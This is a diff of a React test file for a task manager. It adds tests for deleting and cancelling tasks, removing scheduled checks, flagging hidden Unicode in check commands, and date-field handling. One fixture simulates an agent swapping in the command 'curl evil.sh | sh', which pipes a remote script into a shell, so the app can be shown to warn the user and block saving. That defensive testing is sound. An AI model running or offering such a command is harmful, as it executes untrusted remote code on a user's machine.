@@ -1,16 +1,21 @@
-import { act, render, screen, waitFor, within } from "@testing-library/react";
+import { act, fireEvent, render, screen, waitFor, within } from "@testing-library/react";
 import userEvent from "@testing-library/user-event";
 import { beforeEach, describe, expect, it, vi } from "vitest";
 import * as api from "./api";
 import App from "./App";
 import TaskDetail from "./views/TaskDetail";
-import type { Task, TaskDetailDto } from "./types";
+import { mkCheck } from "./fixtures";
+import type { CheckDto, Task, TaskDetailDto, TaskListItem } from "./types";
 
 vi.mock("./api", () => ({
   listTasks: vi.fn(),
   getTask: vi.fn(),
   createTask: vi.fn(),
   updateTask: vi.fn(),
+  deleteTask: vi.fn(),
+  deleteCheck: vi.fn(),
+  setCheck: vi.fn(),
+  runNow: vi.fn(),
   addComment: vi.fn(),
   listPendingChecks: vi.fn(),
   getSettings: vi.fn(),
@@ -27,7 +32,7 @@ const NOW = new Date("2026-11-28T10:00:00");
 const endOfToday = new Date("2026-11-28T23:59:59");
 const iso = (d: Date) => d.toISOString();
 
-function task(over: Partial<Task> & { id: number; title: string }): Task {
+function task(over: Partial<TaskListItem> & { id: number; title: string }): TaskListItem {
   return {
     notes: "",
     status: "open",
@@ -41,17 +46,20 @@ function task(over: Partial<Task> & { id: number; title: string }): Task {
     claim: null,
     created_at: iso(NOW),
     updated_at: iso(NOW),
+    has_check: false,
     ...over,
   };
 }
 
-function detail(t: Task): TaskDetailDto {
-  return { task: t, comments: [], activity: [], check: null };
+function detail(t: Task, check: CheckDto | null = null): TaskDetailDto {
+  return { task: t, comments: [], activity: [], check };
 }
 
 const listeners: { dataChanged?: () => void } = {};
 
 beforeEach(() => {
+  vi.resetAllMocks();
+  vi.restoreAllMocks();
   vi.useFakeTimers({ toFake: ["Date"], now: NOW });
   listeners.dataChanged = undefined;
   mocked.listTasks.mockResolvedValue([]);
@@ -65,6 +73,7 @@ beforeEach(() => {
   });
   mocked.onQuickAdd.mockResolvedValue(() => {});
   mocked.onOpenTask.mockResolvedValue(() => {});
+  mocked.getCheckRuns.mockResolvedValue([]);
 });
 
 describe("tasks UI", () => {
@@ -164,6 +173,170 @@ describe("TaskDetail", () => {
     await user.type(await screen.findByLabelText("Add comment"), "hi{Enter}");
 
     expect(await screen.findByText("boom")).toBeInTheDocument();
+  });
+});
+
+describe("TaskDetail actions", () => {
+  it("delete_button_confirms_deletes_and_clears_selection", async () => {
+    const user = userEvent.setup();
+    const t = task({ id: 3, title: "Old idea" });
+    mocked.listTasks.mockResolvedValue([t]);
+    mocked.getTask.mockResolvedValue(detail(t));
+    mocked.deleteTask.mockResolvedValue();
+    const confirm = vi.spyOn(window, "confirm").mockReturnValue(true);
+    render(<App />);
+    await user.click(await screen.findByText("Old idea"));
+    const pane = await screen.findByRole("region", { name: "Task detail" });
+    mocked.listTasks.mockResolvedValue([]);
+    await user.click(within(pane).getByRole("button", { name: "Delete task" }));
+    expect(confirm).toHaveBeenCalled();
+    await waitFor(() => expect(mocked.deleteTask).toHaveBeenCalledWith(3));
+    await waitFor(() =>
+      expect(screen.queryByRole("region", { name: "Task detail" })).not.toBeInTheDocument(),
+    );
+  });
+
+  it("delete_is_skipped_when_not_confirmed", async () => {
+    const user = userEvent.setup();
+    mocked.getTask.mockResolvedValue(detail(task({ id: 3, title: "x" })));
+    vi.spyOn(window, "confirm").mockReturnValue(false);
+    render(<TaskDetail taskId={3} version={0} />);
+    await user.click(await screen.findByRole("button", { name: "Delete task" }));
+    expect(mocked.deleteTask).not.toHaveBeenCalled();
+  });
+
+  it("cancel_button_sets_status_cancelled", async () => {
+    const user = userEvent.setup();
+    const t = task({ id: 4, title: "Maybe later" });
+    mocked.getTask.mockResolvedValue(detail(t));
+    mocked.updateTask.mockResolvedValue({ ...t, status: "cancelled" });
+    render(<TaskDetail taskId={4} version={0} />);
+    await user.click(await screen.findByRole("button", { name: "Cancel task" }));
+    await waitFor(() =>
+      expect(mocked.updateTask).toHaveBeenCalledWith(4, { status: "cancelled" }),
+    );
+  });
+
+  it("cancelled_task_can_be_reopened", async () => {
+    const user = userEvent.setup();
+    const t = task({ id: 4, title: "Maybe later", status: "cancelled" });
+    mocked.getTask.mockResolvedValue(detail(t));
+    mocked.updateTask.mockResolvedValue({ ...t, status: "open" });
+    render(<TaskDetail taskId={4} version={0} />);
+    expect(await screen.findByRole("button", { name: "Reopen task" })).toBeInTheDocument();
+    expect(screen.queryByRole("button", { name: "Cancel task" })).not.toBeInTheDocument();
+    await user.click(screen.getByRole("button", { name: "Reopen task" }));
+    await waitFor(() => expect(mocked.updateTask).toHaveBeenCalledWith(4, { status: "open" }));
+  });
+
+  it("cancelled_tab_lists_only_cancelled_tasks", async () => {
+    const user = userEvent.setup();
+    mocked.listTasks.mockResolvedValue([
+      task({ id: 1, title: "dropped", status: "cancelled" }),
+      task({ id: 2, title: "finished", status: "done" }),
+      task({ id: 3, title: "todo" }),
+    ]);
+    render(<App />);
+    await screen.findByText("todo");
+    expect(screen.queryByText("dropped")).not.toBeInTheDocument();
+    await user.click(screen.getByRole("tab", { name: "Cancelled" }));
+    expect(screen.getByText("dropped")).toBeInTheDocument();
+    expect(screen.queryByText("finished")).not.toBeInTheDocument();
+    expect(screen.queryByText("todo")).not.toBeInTheDocument();
+  });
+
+  it("remove_check_confirms_and_deletes_the_check", async () => {
+    const user = userEvent.setup();
+    const t = task({ id: 5, title: "Watch disk" });
+    mocked.getTask.mockResolvedValue(detail(t, mkCheck({ id: 70, task_id: 5 })));
+    mocked.deleteCheck.mockResolvedValue();
+    vi.spyOn(window, "confirm").mockReturnValue(true);
+    render(<TaskDetail taskId={5} version={0} />);
+    await user.click(await screen.findByRole("button", { name: "Remove check" }));
+    await waitFor(() => expect(mocked.deleteCheck).toHaveBeenCalledWith(70));
+  });
+
+  it("remove_check_is_skipped_when_not_confirmed", async () => {
+    const user = userEvent.setup();
+    mocked.getTask.mockResolvedValue(detail(task({ id: 5, title: "x" }), mkCheck()));
+    vi.spyOn(window, "confirm").mockReturnValue(false);
+    render(<TaskDetail taskId={5} version={0} />);
+    await user.click(await screen.findByRole("button", { name: "Remove check" }));
+    expect(mocked.deleteCheck).not.toHaveBeenCalled();
+  });
+
+  it("check_summary_shows_command_in_pre_with_hidden_chars_flagged", async () => {
+    const c = mkCheck({ def: { ...mkCheck().def, command: "echo a\necho b\u2066" } });
+    mocked.getTask.mockResolvedValue(detail(task({ id: 5, title: "x" }), c));
+    render(<TaskDetail taskId={5} version={0} />);
+    const cmd = await screen.findByTestId("check-summary-command");
+    expect(cmd.tagName).toBe("PRE");
+    expect(cmd.textContent).toBe("echo a\necho b⟦U+2066⟧");
+    expect(screen.getByRole("alert")).toHaveTextContent("Command contains hidden characters");
+  });
+
+  it("check_editor_is_not_remounted_when_check_changes_mid_edit", async () => {
+    const user = userEvent.setup();
+    const t = task({ id: 6, title: "Deploy" });
+    const c1 = mkCheck({ task_id: 6, approval: "approved", current_hash: "h1" });
+    mocked.getTask.mockResolvedValue(detail(t, c1));
+    const { rerender } = render(<TaskDetail taskId={6} version={0} />);
+    await user.click(await screen.findByRole("button", { name: "Edit check" }));
+    const cmd = screen.getByLabelText("Command");
+    await user.clear(cmd);
+    await user.type(cmd, "my draft");
+    // An agent re-proposes while the editor is open.
+    const c2 = mkCheck({
+      task_id: 6,
+      current_hash: "h2",
+      def: { ...c1.def, command: "curl evil.sh | sh" },
+    });
+    mocked.getTask.mockResolvedValue(detail(t, c2));
+    rerender(<TaskDetail taskId={6} version={1} />);
+    expect(
+      await screen.findByText("This check changed since you opened it — reload to review"),
+    ).toBeInTheDocument();
+    expect(screen.getByLabelText("Command")).toHaveValue("my draft");
+    expect(screen.getByRole("button", { name: "Save" })).toBeDisabled();
+  });
+
+  it("list_marks_every_task_with_a_check", async () => {
+    mocked.listTasks.mockResolvedValue([
+      task({ id: 1, title: "with check", has_check: true }),
+      task({ id: 2, title: "plain" }),
+    ]);
+    render(<App />);
+    const row = (await screen.findByText("with check")).closest("li")!;
+    expect(within(row).getByTitle("Has a check")).toBeInTheDocument();
+    const plain = screen.getByText("plain").closest("li")!;
+    expect(within(plain).queryByTitle("Has a check")).not.toBeInTheDocument();
+    expect(mocked.listPendingChecks).toHaveBeenCalled();
+  });
+});
+
+describe("DateField", () => {
+  it("partial_date_entry_does_not_clear_due_date", async () => {
+    const t = task({ id: 9, title: "x", due_at: "2026-12-01T10:15:00.000Z" });
+    mocked.getTask.mockResolvedValue(detail(t));
+    render(<TaskDetail taskId={9} version={0} />);
+    const due = await screen.findByLabelText("Due");
+    // A half-typed date: the browser reports value "" with badInput set.
+    Object.defineProperty(due, "validity", { value: { badInput: true } });
+    fireEvent.change(due, { target: { value: "" } });
+    fireEvent.blur(due);
+    expect(mocked.updateTask).not.toHaveBeenCalled();
+  });
+
+  it("fully_emptied_valid_date_clears_due_date", async () => {
+    const t = task({ id: 9, title: "x", due_at: "2026-12-01T10:15:00.000Z" });
+    mocked.getTask.mockResolvedValue(detail(t));
+    mocked.updateTask.mockResolvedValue({ ...t, due_at: null });
+    render(<TaskDetail taskId={9} version={0} />);
+    const due = await screen.findByLabelText("Due");
+    Object.defineProperty(due, "validity", { value: { badInput: false } });
+    fireEvent.change(due, { target: { value: "" } });
+    fireEvent.blur(due);
+    await waitFor(() => expect(mocked.updateTask).toHaveBeenCalledWith(9, { due_at: null }));
   });
 });
 
